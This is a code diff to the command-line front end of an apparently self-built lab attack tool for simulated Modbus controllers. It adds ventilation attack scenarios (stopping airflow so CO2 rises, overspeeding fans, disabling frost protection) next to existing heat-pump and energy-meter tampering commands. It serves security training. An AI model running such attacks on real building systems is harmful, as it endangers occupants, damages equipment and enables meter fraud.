@@ -27,6 +27,14 @@ Energy meter (defaults to the meter port):
     python -m pwn_modbus.attacker meter-blackout  # report ~0 power (hide export)
     python -m pwn_modbus.attacker meter-restore   # reset calibration
 
+MVHR ventilation (defaults to the MVHR port):
+
+    python -m pwn_modbus.attacker mvhr-dump       # read the unit (no auth)
+    python -m pwn_modbus.attacker mvhr-stop       # ventilation off -> CO2 climbs
+    python -m pwn_modbus.attacker mvhr-overspeed  # peg the fans past their rating
+    python -m pwn_modbus.attacker mvhr-frost-off  # disable exchanger frost protection
+    python -m pwn_modbus.attacker mvhr-restore    # reset to safe defaults
+
 All scenarios target the local, simulated PLCs in this lab. Using them against any
 system you do not own and have permission to test is illegal.
 """
@@ -37,7 +45,7 @@ import argparse
 import asyncio
 
 from .. import config
-from . import exploits, hp_exploits, meter_exploits, recon
+from . import exploits, hp_exploits, meter_exploits, mvhr_exploits, recon
 
 _HP_SCENARIOS = {
     "hp-dump",
@@ -54,6 +62,13 @@ _METER_SCENARIOS = {
     "meter-overbill",
     "meter-blackout",
     "meter-restore",
+}
+_MVHR_SCENARIOS = {
+    "mvhr-dump",
+    "mvhr-stop",
+    "mvhr-overspeed",
+    "mvhr-frost-off",
+    "mvhr-restore",
 }
 
 
@@ -116,6 +131,13 @@ def main() -> None:
     )
     sub.add_parser("meter-blackout", help="zero the CT ratio so the meter reports ~0 power")
     sub.add_parser("meter-restore", help="reset the meter calibration to x1.000")
+    # MVHR ventilation.
+    sub.add_parser("mvhr-dump", help="read all MVHR telemetry and controls")
+    sub.add_parser("mvhr-stop", help="switch ventilation off so indoor CO2 climbs")
+    p_os = sub.add_parser("mvhr-overspeed", help="peg the fans past their rating")
+    p_os.add_argument("--level", type=int, default=200, help="fan level %% (default: %(default)s)")
+    sub.add_parser("mvhr-frost-off", help="disable the exchanger's frost protection")
+    sub.add_parser("mvhr-restore", help="reset the MVHR unit to safe defaults")
 
     args = parser.parse_args()
 
@@ -123,6 +145,8 @@ def main() -> None:
         defaults = (config.HEATPUMP_HOST, config.HEATPUMP_PORT, config.HEATPUMP_UNIT_ID)
     elif args.scenario in _METER_SCENARIOS:
         defaults = (config.METER_HOST, config.METER_PORT, config.METER_UNIT_ID)
+    elif args.scenario in _MVHR_SCENARIOS:
+        defaults = (config.MVHR_HOST, config.MVHR_PORT, config.MVHR_UNIT_ID)
     else:
         defaults = (config.PLC_HOST, config.PLC_PORT, config.PLC_UNIT_ID)
     host = args.host if args.host is not None else defaults[0]
@@ -151,6 +175,11 @@ def main() -> None:
         "meter-overbill": lambda: meter_exploits.overbill(host, port, unit, args.factor),
         "meter-blackout": lambda: meter_exploits.blackout(host, port, unit),
         "meter-restore": lambda: meter_exploits.restore(host, port, unit),
+        "mvhr-dump": lambda: mvhr_exploits.dump(host, port, unit),
+        "mvhr-stop": lambda: mvhr_exploits.stop(host, port, unit),
+        "mvhr-overspeed": lambda: mvhr_exploits.overspeed(host, port, unit, args.level),
+        "mvhr-frost-off": lambda: mvhr_exploits.frost_off(host, port, unit),
+        "mvhr-restore": lambda: mvhr_exploits.restore(host, port, unit),
     }[args.scenario]
     asyncio.run(coro())
 
